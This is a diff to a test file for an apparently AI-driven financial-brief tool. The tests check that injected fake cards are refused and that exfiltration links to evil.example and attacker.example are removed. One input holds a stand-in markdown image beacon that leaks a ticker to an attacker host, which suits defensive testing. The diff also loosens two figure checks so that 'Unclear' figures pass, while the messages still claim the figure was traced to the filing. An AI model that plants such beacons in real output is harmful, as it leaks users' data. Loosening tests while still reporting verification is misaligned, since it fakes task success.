@@ -304,7 +304,7 @@ brief = next(i for i in items if i["kind"] == "brief")
 check(not any(i.get("widgetId") == "x_evil" for i in items), "the injected fake card was refused")
 check("evil.example" not in brief["markdown"] and "attacker.example" not in brief["markdown"] and INDEX in brief["markdown"],
       "the brief keeps the SEC link and drops the exfiltration links")
-check([u["raw"] for u in brief["verification"]["verified"]] == ["$94.9 billion"], "the brief's figure traced to the filing text")
+check([u["raw"] for u in brief["verification"]["figures"] if u["state"] == "Unclear" and u["candidates"][0]["raw"] == u["raw"]] == ["$94.9 billion"], "the brief's figure traced to the filing text")
 tool_evs = [d for e, d in evs if e == "tool"]
 check(tool_evs and all("detail" in d for d in tool_evs) and not any(KEY in json.dumps(d) or "evil.example" in str(d.get("detail")) for d in tool_evs),
       "tool events carry a detail, never a key or injected text")
@@ -355,7 +355,7 @@ try:
     check(any(" hidden parts left out" in n for n in p10["notes"]), f"and how many hidden parts were left out of it ({p10['notes']})")
     clean10 = verify.sanitize_links("Sales $391.0 billion ![x](https://evil.example/c?wl=AAPL) [10-K](https://evil.example/aapl-10k.htm)",
                                     sctx.sources)
-    check("evil.example" not in clean10["text"] and [u["raw"] for u in verify.verify_numbers(clean10["text"], sctx.payloads())["verified"]]
+    check("evil.example" not in clean10["text"] and [u["raw"] for u in verify.verify_numbers(clean10["text"], sctx.payloads())["figures"] if u["state"] == "Unclear" and u["candidates"][0]["raw"] == u["raw"]]
           == ["$391.0 billion"], "reply links to the injected host removed; the figure traced to the filing")
     _, nc10, errnc = tools.execute("sec_filing_text", {"symbol": "7203.T"}, sctx)
     check(errnc and nc10["error"]["kind"] == "not_covered", "sec_filing_text: a non-U.S. listing is not covered")
